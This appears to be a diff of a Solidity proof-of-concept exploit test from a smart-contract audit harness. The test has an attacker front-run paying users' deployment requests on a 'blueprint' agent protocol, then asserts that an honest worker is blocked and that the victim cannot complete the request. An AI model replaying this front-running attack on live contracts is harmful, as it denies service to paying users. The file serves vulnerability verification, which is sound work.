@@ -1,68 +1,89 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
 
 contract Exploit_108_L04_r1 is ExhibitHarness {
-    uint256 private constant COST = 100;
+    address attacker;
+    address honestWorker;
+    address victimA;
+    address victimB;
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
         _impact("cond_front_run", 1);
 
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), COST);
+        attacker = makeAddr("attacker");
+        honestWorker = makeAddr("honestWorker");
+        victimA = makeAddr("victimA");
+        victimB = makeAddr("victimB");
 
-        uint256 pk = 0xA11CE;
-        address victim = vm.addr(pk);
-        mockToken.mint(victim, COST * 10);
-        vm.prank(victim);
-        mockToken.approve(address(blueprint), type(uint256).max);
+        _victim(victimA);
+        _victim(victimB);
+        _attacker(attacker);
+        _protocol(address(blueprint));
+        _measureToken(address(mockToken));
 
-        bytes32 pidControl = keccak256("control-project");
-        bytes32 pidVictim = keccak256("victim-project");
-        bytes32 reqControl = _createSignedRequest(pk, pidControl, "controlProposal");
-        bytes32 reqVictim = _createSignedRequest(pk, pidVictim, "victimProposal");
+        // admin sets up payment config (normal protocol state)
+        setupPayment();
 
-        address legitWorker = address(0x1234);
-        vm.prank(legitWorker);
+        // two paying users create fresh deployment requests
+        bytes32 pidA = bytes32(uint256(1));
+        bytes32 pidB = bytes32(uint256(2));
+        bytes32 reqA = createPaidAgent(victimA, pidA);
+        bytes32 reqB = createPaidAgent(victimB, pidB);
+
+        // BEFORE attack: honest worker claims a fresh request (legit op, must succeed)
+        vm.prank(honestWorker);
         bool okBefore = _probe(
-            "submitDeploymentRequest",
+            "workerClaim",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pidControl, reqControl)
+            abi.encodeCall(blueprint.submitDeploymentRequest, (pidA, reqA))
         );
-        assertTrue(okBefore, "legit worker could not claim control request");
+        assertTrue(okBefore, "honest worker claim failed before attack");
 
-        address attacker = address(0xBAD);
+        // ATTACK: attacker front-runs and claims victim B's fresh request
         vm.prank(attacker);
-        blueprint.submitDeploymentRequest(pidVictim, reqVictim);
+        blueprint.submitDeploymentRequest(pidB, reqB);
 
-        (, address assigned) = blueprint.requestDeploymentStatus(reqVictim);
-        assertEq(assigned, attacker, "attacker did not capture victim request");
+        (, address deployWorker) = blueprint.requestDeploymentStatus(reqB);
+        assertEq(deployWorker, attacker, "attacker did not get assigned the request");
 
-        vm.prank(legitWorker);
+        // AFTER attack: honest worker cannot claim the same fresh request (DoS)
+        vm.prank(honestWorker);
         bool okAfter = _probe(
-            "submitDeploymentRequest",
+            "workerClaim",
             address(blueprint),
-            abi.encodeWithSignature("submitDeploymentRequest(bytes32,bytes32)", pidVictim, reqVictim)
+            abi.encodeCall(blueprint.submitDeploymentRequest, (pidB, reqB))
         );
-        assertFalse(okAfter, "legit worker can still claim victim request");
+        assertFalse(okAfter, "honest worker could still claim after attack: no DoS");
+
+        // HYPOTHESIS L04: can a non-claimant (honest worker) complete the request
+        // by submitting the proof of deployment? If yes, binding is not permanent.
+        vm.prank(honestWorker);
+        (bool okProof,) = address(blueprint).call(
+            abi.encodeCall(blueprint.submitProofOfDeployment, (pidB, reqB, "proofBase64"))
+        );
+        assertFalse(okProof, "third-party proof submission succeeded: DoS is only a delay");
+
+        // paying user also cannot complete it
+        vm.prank(victimB);
+        (bool okProofUser,) = address(blueprint).call(
+            abi.encodeCall(blueprint.submitProofOfDeployment, (pidB, reqB, "proofBase64"))
+        );
+        assertFalse(okProofUser, "paying user could submit proof: DoS is only a delay");
     }
 
-    function _createSignedRequest(uint256 pk, bytes32 pid, string memory proposal)
-        private
-        returns (bytes32 req)
-    {
-        string memory server = "app.crestal.network";
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, server);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
+    function setupPayment() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 10 ether);
+    }
 
-        address relayer = address(0xB0B);
-        vm.prank(relayer);
-        req = blueprint.createAgentWithTokenWithSig(
-            pid, proposal, address(0), server, address(mockToken), sig
-        );
+    function createPaidAgent(address user, bytes32 pid) private returns (bytes32 requestID) {
+        mockToken.mint(user, 100 ether);
+        vm.startPrank(user);
+        mockToken.approve(address(blueprint), type(uint256).max);
+        requestID =
+            blueprint.createAgentWithToken(pid, "base64Proposal", address(0), "app.crestal.network", address(mockToken));
+        vm.stopPrank();
     }
 }
